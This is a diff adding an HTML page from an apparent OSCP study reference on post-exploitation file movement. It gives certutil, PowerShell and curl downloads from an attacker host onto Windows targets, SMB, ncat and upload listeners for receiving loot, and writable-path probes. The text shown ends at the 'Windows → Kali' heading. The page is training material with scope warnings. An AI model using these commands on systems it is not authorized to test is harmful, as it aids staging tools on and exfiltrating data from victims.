@@ -1,0 +1,466 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+<meta charset="utf-8">
+<meta content="width=device-width,initial-scale=1" name="viewport">
+<title>File Movement · Offensive Security Reference</title>
+<meta content="Situation-driven Windows and Linux file-transfer reference for OSCP and authorized labs" name="description">
+<link href="style.css" rel="stylesheet">
+<link href="layout.css" rel="stylesheet">
+<link href="data:image/svg+xml,%3Csvg%20xmlns=%27http://www.w3.org/2000/svg%27%20viewBox=%270%200%2064%2064%27%3E%3Crect%20width=%2764%27%20height=%2764%27%20rx=%2712%27%20fill=%27%23121318%27/%3E%3Cpath%20d=%27M15%2020l14%2012-14%2012M34%2045h15%27%20fill=%27none%27%20stroke=%27%23a49ab8%27%20stroke-width=%276%27%20stroke-linecap=%27round%27%20stroke-linejoin=%27round%27/%3E%3C/svg%3E" rel="icon">
+<link rel="stylesheet" href="study.css">
+</head>
+<body>
+<a class="skip-link" href="#main-content">Skip to content</a>
+<header class="site-header"><div class="masthead"><a class="brand" href="index.html"><b>offsec</b> / reference</a><nav class="site-groups" aria-label="Main categories"><a class="exam-tab" href="exam.html">Exam</a><a href="quick-cards.html">Cards</a><a href="enumeration.html#first-pass">Recon</a><a href="web-card.html#first">Web</a><a aria-current="true" href="lpe-card.html">Host</a><a href="ad-creds-card.html#start">AD</a><a href="foundations.html">Study</a><a href="cloud-containers.html">Platforms</a></nav><button class="search-launch" type="button" data-open-search>Search <kbd>Ctrl K</kbd></button><details class="site-directory"><summary>All pages</summary><nav class="directory-grid" aria-label="All pages and shortcuts"><div class="directory-home"><b>Home</b><a href="index.html">Offensive security reference</a></div><div><b>Exam</b><a href="exam.html">Exam card</a><a href="cheatsheet.html">Checklist</a><a href="stuck-notes.html">Stuck notes</a><a href="tracker.html">Tracker</a><a href="reporting.html">Reporting</a><a href="report-builder.html">Report builder</a><a href="reports.html">Example reports</a><a href="exam-tool-rules.html">Tool rules</a><a href="assessment.html">Assessment &amp; retest</a><a href="workflows.html">Next step &amp; fallback</a><a href="field-reporting.html">Evidence &amp; submission</a><a href="field-fallbacks.html">Exam-day fallbacks</a><a href="field-reporting-checklist.html">Reporting checklist</a></div><div><b>Quick cards</b><a href="quick-cards.html">Choose a task</a><a href="web-card.html">Web foothold</a><a href="shell-card.html">Shell and terminal</a><a href="transfer-card.html">File transfer</a><a href="lpe-card.html">Privilege escalation</a><a href="ad-creds-card.html">AD credentials</a><a href="host-creds-card.html">Standalone credentials</a><a href="access-card.html">Credential access</a><a href="creds-card.html">Credential sources</a><a href="scripts-card.html">Run or adapt a script</a><a href="powershell-card.html">PowerShell scripts</a><a href="database-card.html">Database session</a><a href="pivot-card.html">Pivot and route</a></div><div><b>Enumerate</b><a href="enumeration.html">Enumeration</a><a href="services.html">Services</a><a href="output.html">Tool output</a><a href="recognize.html">Recognize → Verify</a><a href="field-autorecon.html">AutoRecon guide</a></div><div><b>Web</b><a href="web.html">Web decisions</a><a href="web-manual.html">Manual workbench</a><a href="browser-security.html">Browser &amp; federation</a></div><div><b>Exploit</b><a href="tools.html">Command hub</a><a href="chains.html">Chaining</a><a href="transfers.html" aria-current="page">File movement</a><a href="privesc.html">Privilege escalation</a><a href="penelope.html">Penelope guide</a><a href="evil-winrm.html">Evil-WinRM</a><a href="tool-sources.html">Tool sources &amp; build</a><a href="credentials.html">Credentials</a><a href="pivoting.html">Pivoting</a><a href="credential-workflows.html">Credential tasks</a><a href="script-workflows.html">Script tasks</a><a href="dll-hijack-workflow.html">DLL hijacking</a></div><div><b>AD</b><a href="ad.html">Active Directory</a><a href="nxc-modules.html">NetExec modules</a><a href="kerberos-workflows.html">Kerberos tickets</a><a href="identity-workflows.html">Identity workflows</a><a href="field-bloodhound.html">BloodHound guide</a></div><div><b>Study</b><a href="foundations.html">Foundations</a><a href="study.html">PEN-200 study</a><a href="advanced.html">Specialist labs</a><a href="htb.html">HTB workflow</a><a href="references.html">References</a><a href="oscp-crosswalk.html">OSCP coverage check</a><a href="recognition-static.html">Static recognition catalog</a><a href="checklist-static.html">Static checklist</a></div><div><b>Platforms</b><a href="cloud-containers.html">Cloud &amp; containers</a><a href="source-ci.html">Source &amp; CI/CD</a><a href="platforms.html">Hosts, networks &amp; devices</a><a href="binary-forensics.html">Binary, forensics &amp; crypto</a></div><div class="directory-shortcuts"><b>Direct section shortcuts</b><a href="oscp-function-compatibility.html?study=pen200">OSCP tool function audit</a><a href="reporting.html#nav-qa">Report final QA</a><a href="study.html#nav-scanning">Vulnerability-scanning theory</a><a href="privesc.html#linux-privilege-escalation-manual-fallback">Manual Linux privilege escalation</a><a href="privesc.html#windows-privilege-escalation-manual-fallback">Manual Windows privilege escalation</a><a href="tools.html#shells-and-transfer-writable-directories">Writable-directory checks</a><a href="privesc.html#windows-privilege-escalation-mimikatz">Mimikatz</a><a href="tools.html#operator-qol">Terminal and file helpers</a><a href="enumeration.html#niche">Niche enumeration</a><a href="web-manual.html#stuck">Manual web: stuck protocol</a><a href="nxc-modules.html#nav-lsassy-under-pressure">lsassy troubleshooting</a><a href="output.html#reading-contract">How to interpret tool output</a><a href="identity-workflows.html#adcs-taxonomy">Certificate taxonomy</a><a href="oscp-crosswalk.html#bok-map">Current public OSCP crosswalk</a><a href="credential-workflows.html#ad-credential-flow">AD credential route</a><a href="credential-workflows.html#standalone-credential-flow">Standalone credential route</a><a href="script-workflows.html#run-enumerator">Run one enumerator</a><a href="transfer-card.html#verify">Verify a transferred file</a><a href="database-card.html#context">Database identity and capability</a></div><div class="directory-added"><b>Build &amp; research</b><a href="poc-build-hub.html">PoC build &amp; repair</a><a href="kali-cpp-poc-card.html">Kali C/C++ PoC build</a><a href="exploit-research.html">Exploit research</a></div><div class="directory-improvements"><b>Exam &amp; recovery</b><a href="diagnostic-hub.html">Error-first diagnostics</a><a href="oscp-command-quickcheck.html">OSCP command labels</a><a href="tool-readiness.html">Local tool preflight</a><a href="offline-use.html">Offline reference</a></div><div class="directory-privileges"><b>Windows token rights</b><a href="whoami-priv-card.html">whoami /priv quick triage</a><a href="windows-privilege-baselines.html">All 36 privileges</a><a href="runascs-reference.html">RunasCs execution</a><a href="windows-token-effective-access.html">Token and effective access</a><a href="gpo-control-workflow.html">GPO control workflow</a><a href="runascs-failure-matrix.html">RunasCs failure analysis</a><a href="oscp-workflow-eligibility.html">OSCP workflow eligibility</a><a href="windows-privilege-playbooks.html">Eight privilege playbooks</a></div><div class="directory-privilege-playbooks"><b>Privilege playbooks</b><a href="windows-privilege-playbooks.html">Eight privilege routes</a><a href="windows-token-context.html">Token and access context</a><a href="gpo-control-impact.html">GPO impact</a><a href="windows-privilege-failures.html">Failure diagnosis</a></div><div class="directory-local-labs"><b>Local services and labs</b><a href="local-service-access.html">Native clients and local services</a></div></nav></details></div><nav class="page-tabs" aria-label="Exploit pages"><a href="transfers.html" aria-current="page">File movement</a><a href="shell-card.html">Shell and terminal</a><a href="script-workflows.html">Script tasks</a><a href="tools.html">Command hub</a></nav></header><div class="reference-utilities" data-layout-ui=""><details class="oscp-safety-banner" id="oscp-tool-policy-warning"><summary>OSCP tool rules</summary><div class="utility-body"><strong>Check the function and prerequisites.</strong> Tool names do not grant permission. Verify exact flags, modules, spoofing/automation restrictions, and Metasploit one-target limits. <a href="oscp-tool-safety.html?study=pen200">Review tool eligibility and command prerequisites</a>.</div></details><details class="study-settings"><summary>Study settings</summary><div class="study-bar" data-layout-ui=""><label for="study-mode-select">Study mode</label><select id="study-mode-select" disabled><option value="all">All content</option><option value="pen200">OSCP / PEN-200</option><option value="gxpn">GXPN</option><option value="gxcs">GXCS</option><option value="gxpt">GXPT</option><option value="osep">OSEP</option><option value="cissp">CISSP</option><option value="cpts">CPTS</option></select><button type="button" class="btn" id="study-mode-apply" disabled>Apply</button><a href="study-hub.html">Study routes</a><a href="index.html?study=all#encyclopedia-map">All content</a><p class="study-mode-status" id="study-mode-status" role="status" aria-live="polite">Study controls need JavaScript. The static Study routes and All content links work without it.</p><div class="study-save-actions" id="study-save-actions" hidden><button class="btn" type="button" id="study-switch-export">Export study recovery</button><button class="btn" type="button" id="study-switch-continue">Continue after export</button><button class="btn" type="button" id="study-switch-cancel">Stay on this page</button></div></div>
+</details></div><noscript><div class="wrap script-fallback"><strong>JavaScript is disabled.</strong> Read with All pages, topic links and browser Find. <a href="recognition-static.html">Static recognition catalog</a> · <a href="checklist-static.html">Static checklist</a> · <a href="workflows.html#manual-journal">Manual tracker</a>. Saved OSCP filters and progress do not apply.</div><style>.back-top{position:static;display:block;width:max-content;margin:1rem}.site-header{position:relative}.masthead{display:flex;flex-wrap:wrap;align-items:center}.masthead .brand{flex:0 1 auto;min-width:0}.site-directory{flex:0 1 auto;min-width:0;max-width:100%}.site-directory[open]{flex:0 0 100%}.site-directory[open]>summary{width:max-content;max-width:100%}.site-directory .directory-grid{position:static;width:100%;max-height:none;overflow:visible}.search-launch,.jump-toolbar,.topic-filter-label,#topic-filter,.rx-search,.rx-chips,.rx-evidence,.copy,.mode-switch,.controls,.picker-controls,.filterbar,.transfer-picker,.transfer-search,.bar{display:none!important}.site-directory{display:block!important}</style></noscript>
+<main class="wrap" data-collapse="h2" id="main-content" tabindex="-1"><h1>File movement</h1>
+<aside class="callout good novice-primer">New to this? <strong>This is how you move a file between Kali and a target</strong> (upload a tool, pull down loot). Pick by direction (Kali→target or target→Kali) and what is already installed. The usual pattern: start a server on Kali (<code>python3 -m http.server 8000</code>), then download from the target. Always land files in a writable folder and verify the file arrived (hash).</aside><p class="note"><a href="transfer-card.html">File transfer quick card</a> · <a href="quick-cards.html">Choose another task</a> · <a href="stuck-notes.html#shells-transfers">Stuck? Shells &amp; transfers checklist</a> · <a href="references.html#nav-lolbas">LOLBAS</a>.</p>
+<p class="note">In a hurry? The <a href="shell-card.html#to-win">shells &amp; transfers quick card</a> has the common transfer one-liners on one screen.</p><p class="lede">Choose by destination, direction, and channel. Start with the simplest protocol already available, stage in a confirmed writable path, verify the file, then stop the temporary service. Examples use <code>$IP</code>, <code>$LHOST</code>, <code>$LPORT</code>, <code>$U</code>, <code>$P</code>, <code>$DOMAIN</code>, <code>$FILE</code>, and <code>$DEST</code>. Set variables in the shell executing each command: Bash/PowerShell use <code>$NAME</code>, CMD uses <code>%NAME%</code>. Values do not carry from Kali into a target shell. In FTP, SFTP, Evil-WinRM transfer commands and other tool consoles, replace placeholders literally.</p><p class="chain-link"><strong>A transfer is one step in a chain:</strong> <a href="chains.html#shell-context">Check execution context and the next capability</a>.</p>
+
+
+<div class="hero-meta"><span class="tag manual">NATIVE FIRST</span><span class="tag care">VERIFY HASH</span><span class="tag manual">MANUAL TRANSFER</span></div>
+<div class="callout danger"><strong>Exam data boundary:</strong> move files only between your assigned exam machines and the proctored/shared host, and only when necessary to compromise the target. Do not upload exam-derived files, hashes, secrets, or source code to third-party services. Delete downloaded exam material when the objective is complete.</div>
+<div class="jump-toolbar" data-layout-ui=""><label for="section-jump">On this page</label><select id="section-jump"><option value="">Jump to a section…</option><option value="workflow">The six-step transfer loop</option><option value="picker-title">Pick the situation</option><option value="nav-choose-the-least-fragile-route">Choose the least-fragile route</option><option value="nav-prepare-both-ends">Prepare both ends CORE</option><option value="nav-kali-side-services">Kali-side services</option><option value="nav-kali-windows">Kali → Windows</option><option value="nav-windows-kali">Windows → Kali</option><option value="nav-kali-linux-unix">Kali → Linux / Unix</option><option value="nav-linux-unix-kali">Linux / Unix → Kali</option><option value="nav-authenticated-service-transfers">Authenticated service transfers</option><option value="nav-web-database-and-constrained-command-shells">Web, database, and constrained command shells</option><option value="nav-target-target-and-segmented-networks">Target → target and segmented networks</option><option value="nav-verify-and-clean-up">Verify and clean up CORE</option><option value="nav-failure-router">Failure router</option><option value="nav-primary-references">Primary references</option><option value="scp-transport-fallback">SCP transport failure: SFTP versus legacy SCP</option></select><button class="topics-toggle" type="button" aria-controls="topic-directory" aria-expanded="false">Topics</button></div><details class="topic-directory" data-layout-ui="" id="topic-directory"><summary>Browse every topic on this page <span>47</span></summary><label class="topic-filter-label" for="topic-filter">Filter topic titles</label><input id="topic-filter" type="search" placeholder="Find a subsection…"><nav aria-label="All topics on this page"><ul class="topic-list"><li class="topic-major"><a href="#workflow">The six-step transfer loop</a></li><li class="topic-major"><a href="#picker-title">Pick the situation</a></li><li class="topic-major"><a href="#nav-choose-the-least-fragile-route">Choose the least-fragile route</a></li><li class="topic-major"><a href="#nav-prepare-both-ends">Prepare both ends CORE</a></li><li class="topic-minor"><a href="#nav-confirm-the-route">Confirm the route</a></li><li class="topic-minor"><a href="#nav-choose-a-writable-staging-path">Choose a writable staging path</a></li><li class="topic-minor"><a href="#writable-one-liners">Writable-directory one-liners</a></li><li class="topic-major"><a href="#nav-kali-side-services">Kali-side services</a></li><li class="topic-minor"><a href="#nav-read-only-http-download-server">Read-only HTTP download server</a></li><li class="topic-minor"><a href="#nav-authenticated-upload-receiver">Authenticated upload receiver</a></li><li class="topic-minor"><a href="#nav-authenticated-smb-share">Authenticated SMB share</a></li><li class="topic-minor"><a href="#nav-raw-one-file-receiver">Raw one-file receiver</a></li><li class="topic-minor"><a href="#nav-penelope-transfer-helpers">Penelope transfer helpers</a></li><li class="topic-major"><a href="#nav-kali-windows">Kali → Windows</a></li><li class="topic-minor"><a href="#nav-http-with-built-in-clients">HTTP with built-in clients</a></li><li class="topic-minor"><a href="#nav-smb-copy-from-kali">SMB copy from Kali</a></li><li class="topic-minor"><a href="#nav-small-file-through-base64">Small file through base64</a></li><li class="topic-minor"><a href="#nav-certutil-fallback">Certutil fallback</a></li><li class="topic-major"><a href="#nav-windows-kali">Windows → Kali</a></li><li class="topic-minor"><a href="#nav-http-multipart-upload">HTTP multipart upload</a></li><li class="topic-minor"><a href="#nav-copy-into-the-kali-smb-share">Copy into the Kali SMB share</a></li><li class="topic-minor"><a href="#nav-raw-tcp-stream">Raw TCP stream</a></li><li class="topic-minor"><a href="#nav-small-text-or-binary-through-command-output">Small text or binary through command output</a></li><li class="topic-major"><a href="#nav-kali-linux-unix">Kali → Linux / Unix</a></li><li class="topic-minor"><a href="#nav-http-download-fallbacks">HTTP download fallbacks</a></li><li class="topic-minor"><a href="#nav-scp-from-kali">SCP from Kali</a></li><li class="topic-minor"><a href="#nav-ftp-client-when-the-service-already-exists">FTP client when the service already exists</a></li><li class="topic-minor"><a href="#nav-small-file-through-base64-2">Small file through base64</a></li><li class="topic-major"><a href="#nav-linux-unix-kali">Linux / Unix → Kali</a></li><li class="topic-minor"><a href="#nav-authenticated-http-upload">Authenticated HTTP upload</a></li><li class="topic-minor"><a href="#nav-scp-back-to-kali">SCP back to Kali</a></li><li class="topic-minor"><a href="#nav-stream-a-file-or-directory">Stream a file or directory</a></li><li class="topic-major"><a href="#nav-authenticated-service-transfers">Authenticated service transfers</a></li><li class="topic-minor"><a href="#nav-netexec-smb">NetExec SMB</a></li><li class="topic-minor"><a href="#nav-netexec-mssql">NetExec MSSQL</a></li><li class="topic-minor"><a href="#nav-winrm-and-ssh-clients">WinRM and SSH clients</a></li><li class="topic-major"><a href="#nav-web-database-and-constrained-command-shells">Web, database, and constrained command shells</a></li><li class="topic-major"><a href="#nav-target-target-and-segmented-networks">Target → target and segmented networks</a></li><li class="topic-minor"><a href="#nav-windows-windows-over-an-existing-smb-path">Windows → Windows over an existing SMB path</a></li><li class="topic-minor"><a href="#nav-linux-linux-over-ssh">Linux → Linux over SSH</a></li><li class="topic-minor"><a href="#nav-raw-relay-when-one-side-cannot-listen">Raw relay when one side cannot listen</a></li><li class="topic-major"><a href="#nav-verify-and-clean-up">Verify and clean up CORE</a></li><li class="topic-minor"><a href="#nav-linux">Linux</a></li><li class="topic-minor"><a href="#nav-windows">Windows</a></li><li class="topic-major"><a href="#nav-failure-router">Failure router</a></li><li class="topic-major"><a href="#nav-primary-references">Primary references</a></li><li class="topic-major"><a href="#scp-transport-fallback">SCP transport failure: SFTP versus legacy SCP</a></li></ul></nav><p class="topic-empty" hidden>No matching titles. Use Search site to search inside the notes.</p></details><h2 id="workflow">The six-step transfer loop</h2>
+<div aria-label="File movement workflow" class="cue-strip">
+<div class="cue" data-step="1"><b>Direction</b><span>To target, from target, or host-to-host?</span></div>
+<div class="cue" data-step="2"><b>Reachability</b><span>Which side can initiate and which side can listen?</span></div>
+<div class="cue" data-step="3"><b>Native path</b><span>Reuse HTTP, SMB, SSH, FTP, NFS, WinRM, or MSSQL.</span></div>
+<div class="cue" data-step="4"><b>Stage</b><span>Confirm a writable path, free space, architecture, and mount policy.</span></div>
+<div class="cue" data-step="5"><b>Transfer</b><span>Use one bounded command and watch both ends.</span></div>
+<div class="cue" data-step="6"><b>Verify</b><span>Size, SHA-256, file type, permissions, then clean up.</span></div>
+</div>
+<section aria-labelledby="picker-title" class="transfer-picker">
+<div class="section-kicker">Recognition over recall</div>
+<h2 id="picker-title">Pick the situation</h2>
+<div class="picker-grid">
+<label>Target OS
+      <select id="transferOs"><option value="all">Any OS</option><option value="windows">Windows</option><option value="linux">Linux / Unix</option></select>
+</label>
+<label>Direction
+      <select id="transferDirection"><option value="all">Any direction</option><option value="to-target">Kali → target</option><option value="from-target">Target → Kali</option><option value="host-host">Target → target</option></select>
+</label>
+<label>Available channel
+      <select id="transferChannel"><option value="all">Any channel</option><option value="http">HTTP / HTTPS</option><option value="smb">SMB</option><option value="ssh">SSH / SFTP</option><option value="ftp">FTP</option><option value="winrm">WinRM</option><option value="mssql">MSSQL</option><option value="raw">Raw TCP</option><option value="manual">Clipboard / base64</option></select>
+</label>
+<label>Access
+      <select id="transferAccess"><option value="all">Any access</option><option value="shell">Command shell</option><option value="webshell">Web / DB command only</option><option value="creds">Known credentials</option></select>
+</label>
+</div>
+<div class="bar-in transfer-search">
+<input aria-label="Filter transfer recipes" id="q" placeholder="filter recipes, commands, or constraints…" type="search">
+<button class="btn" id="transferReset" type="button">Reset</button>
+<span aria-live="polite" class="tally" id="transferTally"></span>
+</div>
+</section>
+<nav aria-label="Page sections" class="mini-nav">
+<a href="#choose">Choose</a><a href="#prepare">Prepare</a><a href="#kali-services">Kali services</a>
+<a href="#windows-in">To Windows</a><a href="#windows-out">From Windows</a>
+<a href="#linux-in">To Linux</a><a href="#linux-out">From Linux</a>
+<a href="#authenticated">Authenticated</a><a href="#constrained">Constrained shells</a>
+<a href="#host-host">Host-to-host</a><a href="#verify">Verify</a><a href="#failures">Failures</a>
+</nav>
+<section id="choose">
+<h2 id="nav-choose-the-least-fragile-route">Choose the least-fragile route</h2>
+<div class="table-wrap"><table class="matrix transfer-matrix"><caption class="visually-hidden">Choose the least-fragile route reference table</caption>
+<thead><tr><th>Observation</th><th>First choice</th><th>Why</th><th>Fallback</th></tr></thead>
+<tbody>
+<tr><td>Target can reach Kali over HTTP</td><td>Python HTTP server + <code>curl</code>, <code>wget</code>, or <code>iwr</code></td><td>Fast, visible, no target credentials required</td><td>SMB, raw TCP, base64</td></tr>
+<tr><td>Windows target can reach TCP/445</td><td>Authenticated Impacket SMB share</td><td>Native copy syntax; good for binaries and multiple files</td><td>HTTP</td></tr>
+<tr><td>You have SMB or MSSQL credentials</td><td>NetExec <code>--put-file</code> / <code>--get-file</code></td><td>No temporary listener on the target</td><td>Native client</td></tr>
+<tr><td>You have SSH credentials</td><td><code>scp</code> / <code>sftp</code></td><td>Encrypted, bidirectional, reliable</td><td>NetExec SSH, HTTP</td></tr>
+<tr><td>Target must send loot to Kali</td><td>Authenticated <code>uploadserver</code> or SMB</td><td>Clear destination and server-side confirmation</td><td>Ncat single stream</td></tr>
+<tr><td>Only a one-shot command works</td><td>Native downloader or short base64</td><td>Does not depend on an interactive session</td><td>Chunked text output</td></tr>
+<tr><td>Neither endpoint can listen</td><td>Existing authenticated service or already established in-scope pivot</td><td>Works with egress-only paths</td><td>Small manual transfer</td></tr>
+</tbody></table></div>
+<div class="recheck-strip"><strong>Do not invent a new channel too early:</strong> an already authenticated SMB, SSH, FTP, WinRM, MSSQL, NFS, or web session is usually more reliable than introducing another binary or listener.</div>
+</section>
+<div id="transferRecipes">
+<section class="transfer-recipe" data-access="shell webshell creds" data-channel="http smb ssh ftp raw manual" data-direction="to-target from-target host-host" data-os="windows linux" id="prepare">
+<h2 id="nav-prepare-both-ends">Prepare both ends <span class="tag core">CORE</span></h2>
+<div class="grid-2">
+<div class="panel"><h3 id="nav-confirm-the-route">Confirm the route</h3><pre><button class="copy" type="button">copy</button><code># Kali: correct VPN address and listener
+ip -br addr show tun0
+ss -lntup
+
+# Target: test only the port you intend to use
+# Linux
+curl -I --max-time 5 http://${LHOST}:8000/
+# Windows PowerShell
+Test-NetConnection $LHOST -Port 8000</code></pre></div>
+<div class="panel"><h3 id="nav-choose-a-writable-staging-path">Choose a writable staging path</h3><pre><button class="copy" type="button">copy</button><code># Linux — verify, do not assume /tmp or /dev/shm is executable
+id; pwd; df -h . /tmp /dev/shm 2&gt;/dev/null
+f=$(mktemp /tmp/.write-test.XXXXXX) &amp;&amp; rm -- "$f"
+findmnt -T /tmp -o TARGET,OPTIONS 2&gt;/dev/null
+findmnt -T /dev/shm -o TARGET,OPTIONS 2&gt;/dev/null
+
+# Windows CMD (use the create/delete check below to prove write access)
+echo %TEMP% &amp; whoami
+# Windows PowerShell
+$env:TEMP; Test-Path $env:TEMP; whoami</code></pre></div>
+</div>
+<h3 id="writable-one-liners">Writable-directory one-liners</h3>
+<pre><button class="copy" type="button">copy</button><code># Linux / Unix — proves create/delete in common staging paths
+for d in "$PWD" /tmp /var/tmp /dev/shm "${HOME:-}" /opt /srv /var/www /var/www/html; do [ -d "$d" ] || continue; if f=$(mktemp "$d/.write-test.XXXXXX" 2&gt;/dev/null); then if rm -- "$f"; then printf '[+] create/delete: %s\n' "$d"; else printf '[!] created; cleanup failed: %s\n' "$f"; fi; else printf '[-] create blocked: %s\n' "$d"; fi; done</code></pre>
+<pre><button class="copy" type="button">copy</button><code># Windows PowerShell — proves create/delete without trusting ACL appearance
+@((Get-Location).Path,$env:TEMP,$env:TMP,'C:\Windows\Temp','C:\Users\Public','C:\ProgramData','C:\inetpub\wwwroot') | Where-Object { $_ -and (Test-Path -LiteralPath $_ -PathType Container) } | Sort-Object -Unique | ForEach-Object { $d=$_; $f=Join-Path $d ('.write-test-{0}.tmp' -f [guid]::NewGuid()); $made=$false; try { $s=[IO.File]::Open($f,[IO.FileMode]::CreateNew,[IO.FileAccess]::Write,[IO.FileShare]::None); $made=$true; $s.Dispose(); Remove-Item -LiteralPath $f -Force -ErrorAction Stop; "[+] create/delete: $d" } catch { if ($made) { "[!] created; cleanup failed: $f" } else { "[-] create blocked: $d" } } }</code></pre>
+<div class="callout warn"><strong>Separate write from execution:</strong> after choosing a path, check mount options or Windows application-control policy before assuming a transferred binary can run. A CMD fallback is available in <a href="tools.html#shells-and-transfer-writable-directories">Commands → Writable directories</a>.</div>
+<pre><button class="copy" type="button">copy</button><code># Architecture and file identity before selecting a payload
+uname -a; uname -m; file $FILE                       # Linux
+echo %PROCESSOR_ARCHITECTURE%                        # Windows CMD
+[Environment]::Is64BitOperatingSystem                # Windows PowerShell
+Get-CimInstance Win32_OperatingSystem | select Caption,OSArchitecture</code></pre>
+<div class="callout warn"><strong>Writable does not mean executable.</strong> AppLocker, WDAC, Defender, mount options such as <code>noexec</code>, service-account permissions, and architecture can all block a correctly transferred file. Test those assumptions separately.</div>
+</section>
+<section class="transfer-recipe" data-access="shell webshell creds" data-channel="http smb raw" data-direction="to-target from-target" data-os="windows linux" id="kali-services">
+<h2 id="nav-kali-side-services">Kali-side services</h2>
+<h3 id="nav-read-only-http-download-server">Read-only HTTP download server</h3>
+<pre><button class="copy" type="button">copy</button><code>mkdir -p ~/exam/serve &amp;&amp; cd ~/exam/serve
+python3 -m http.server 8000 --bind "$LHOST"
+
+# Confirm locally and from the target before debugging the downloader
+curl -I http://${LHOST}:8000/$FILE</code></pre>
+<div class="callout"><strong>Scope the directory:</strong> serve a dedicated folder, not your home or exam root. Python’s basic server exposes readable files and follows symbolic links, including links leading outside the document root. Inspect the served tree and remove external symlinks before starting it. Stop the server after use.</div>
+<p class="note">Set <code>TRANSFER_PASS</code> to a unique temporary transfer credential separately in each sending/receiving shell. Do not reuse <code>$P</code>, which holds a target account password. PowerShell clients that use a credential object should enter <code>transfer</code> and this temporary password.</p>
+<h3 id="nav-authenticated-upload-receiver">Authenticated upload receiver</h3>
+<pre><button class="copy" type="button">copy</button><code># Prepare before the exam; use uploadserver 6.0.3 or newer
+mkdir -p ~/exam/incoming &amp;&amp; cd ~/exam/incoming
+uvx --from uploadserver uploadserver \
+  --bind "$LHOST" --basic-auth-upload "transfer:$TRANSFER_PASS" 8000
+
+# Upload endpoint: http://${LHOST}:8000/upload
+# Stop the service immediately after the transfer.</code></pre>
+<div class="callout warn"><strong>Plain HTTP exposes Basic credentials in transit.</strong> The PowerShell HTTP example explicitly permits unencrypted Basic authentication; use a temporary transfer-only password, bind to the VPN address, keep the directory isolated, and prefer SMB/SCP when they are already available.</div>
+<h3 id="nav-authenticated-smb-share">Authenticated SMB share</h3>
+<pre><button class="copy" type="button">copy</button><code>mkdir -p ~/exam/share
+sudo impacket-smbserver SHARE ~/exam/share -smb2support \
+  -username transfer -password "$TRANSFER_PASS" -ip "$LHOST"
+
+# Use -readonly when the target only needs to download:
+sudo impacket-smbserver SHARE ~/exam/share -smb2support -readonly \
+  -username transfer -password "$TRANSFER_PASS" -ip "$LHOST"</code></pre>
+<h3 id="nav-raw-one-file-receiver">Raw one-file receiver</h3>
+<pre><button class="copy" type="button">copy</button><code># Receiver starts first. Ncat --send-only closes cleanly after EOF.
+ncat -lvnp $LPORT &gt; received.bin
+
+# Legacy nc variants differ; prefer ncat and verify the received hash.</code></pre>
+<h3 id="nav-penelope-transfer-helpers">Penelope transfer helpers</h3>
+<pre><button class="copy" type="button">copy</button><code># OSCP-restricted mode; serve one file or directory over HTTP (all builds)
+penelope -O -i tun0 -s "$FILE"
+
+# Upload receiver: newer builds only; check first (0 = not available)
+penelope -h | grep -c -- '--upload-dir'
+mkdir -p ~/exam/incoming
+penelope -O -i tun0 -s -u -ud ~/exam/incoming
+
+# Inside a session: F12 (PTY) / Ctrl-D (readline) opens the menu
+help upload
+help download
+upload ~/exam/serve/$FILE    # lands in the target shell's current directory
+download /path/loot.zip      # saved under ~/.penelope/sessions/HOST/downloads/
+run cleanup                  # remove what this session uploaded</code></pre>
+<p class="note"><strong>Directory semantics differ by build.</strong> On the v0.21.0 tag (Kali's package when checked), menu <code>cd</code> changes <em>Kali's</em> directory, there is no <code>lcd</code>, and <code>upload</code> has no <code>-o</code>. To choose the target directory, <code>cd</code> in the target shell before opening the menu. Newer builds: <code>cd</code> is remote, <code>lcd</code> is local, and <code>upload FILE -o DIR</code> works. Check with <code>help lcd</code>.</p>
+<div class="callout warn"><strong>Keep <code>-O</code> enabled.</strong> It is an upstream safety mode, not OffSec approval. Do not connect Penelope to an AI/LLM client, invoke automatic exploitation, or exceed Meterpreter's one-target limit. Leave persistence off as a conservative default because it changes target state. Windows session support is currently described upstream as experimental.</div>
+</section>
+<section class="transfer-recipe" data-access="shell webshell creds" data-channel="http smb manual" data-direction="to-target" data-os="windows" id="windows-in">
+<h2 id="nav-kali-windows">Kali → Windows</h2>
+<h3 id="nav-http-with-built-in-clients">HTTP with built-in clients</h3>
+<pre><button class="copy" type="button">copy</button><code># PowerShell: preferred explicit destination
+Invoke-WebRequest -UseBasicParsing -Uri "http://${LHOST}:8000/$FILE" -OutFile "$env:TEMP\$FILE"
+iwr -UseBasicParsing "http://${LHOST}:8000/$FILE" -OutFile "$env:TEMP\$FILE"
+
+# Windows curl.exe: use the .exe name inside PowerShell 5.1 to avoid aliases
+curl.exe -fL "http://${LHOST}:8000/$FILE" -o "$env:TEMP\$FILE"
+
+# Older PowerShell fallback
+(New-Object Net.WebClient).DownloadFile(
+  "http://${LHOST}:8000/$FILE", "$env:TEMP\$FILE")
+
+# Verify presence before execution
+Get-Item "$env:TEMP\$FILE" | select FullName,Length</code></pre>
+<h3 id="nav-smb-copy-from-kali">SMB copy from Kali</h3>
+<pre><button class="copy" type="button">copy</button><code># CMD — authenticate to the temporary Kali share, copy, then remove session
+net use "\\%LHOST%\SHARE" /user:transfer "%TRANSFER_PASS%"
+copy "\\%LHOST%\SHARE\%FILE%" "%TEMP%\%FILE%"
+net use "\\%LHOST%\SHARE" /delete
+
+# PowerShell equivalent copy
+Copy-Item "\\$LHOST\SHARE\$FILE" "$env:TEMP\$FILE"</code></pre>
+<details class="deep-dive"><summary id="nav-small-file-through-base64">Small file through base64</summary><div class="details-body">
+<pre><button class="copy" type="button">copy</button><code># Kali: produce one line for a small binary
+base64 -w0 $FILE
+
+# Windows PowerShell: paste BASE64 without spaces or line wrapping
+[IO.File]::WriteAllBytes("$env:TEMP\$FILE",
+  [Convert]::FromBase64String('BASE64'))</code></pre>
+<p>Use this only when a network transfer is unavailable and the file is small. Clipboard truncation and wrapping are common; always compare hashes.</p>
+</div></details>
+<details class="deep-dive"><summary id="nav-certutil-fallback">Certutil fallback</summary><div class="details-body">
+<pre><button class="copy" type="button">copy</button><code>REM CMD
+certutil -urlcache -split -f "http://%LHOST%:8000/%FILE%" "%TEMP%\%FILE%"
+certutil -hashfile "%TEMP%\%FILE%" SHA256</code></pre>
+<p><code>certutil</code> is widely monitored and may be blocked. Prefer <code>curl.exe</code> or <code>Invoke-WebRequest</code>; treat this as a compatibility fallback, not the default.</p>
+</div></details>
+</section>
+<section class="transfer-recipe" data-access="shell webshell creds" data-channel="http smb raw manual" data-direction="from-target" data-os="windows" id="windows-out">
+<h2 id="nav-windows-kali">Windows → Kali</h2>
